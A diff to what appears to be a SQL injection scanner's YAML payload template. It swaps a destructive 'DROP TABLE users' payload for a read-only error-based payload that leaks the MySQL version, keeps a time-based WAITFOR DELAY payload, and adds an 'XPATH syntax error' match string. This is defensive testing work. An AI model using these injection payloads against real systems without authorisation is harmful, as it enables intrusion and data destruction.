@@ -18,8 +18,8 @@ payloads:
     description: Boolean-based always-false injection
 
   - id: error_based
-    payload: "'; DROP TABLE users; -- "
-    description: Error-based injection that triggers SQL errors
+    payload: "' AND EXTRACTVALUE(1, CONCAT(0x7e, VERSION())) -- "
+    description: Error-based injection that makes MySQL report its version in an error (reads, never changes data)
 
   - id: time_based
     payload: "'; WAITFOR DELAY '00:00:05'; -- "
@@ -31,6 +31,7 @@ match_criteria:
     - "SQL syntax"
     - "mysql_fetch"
     - "syntax error in query"
+    - "XPATH syntax error"
 
 request:
   method: GET
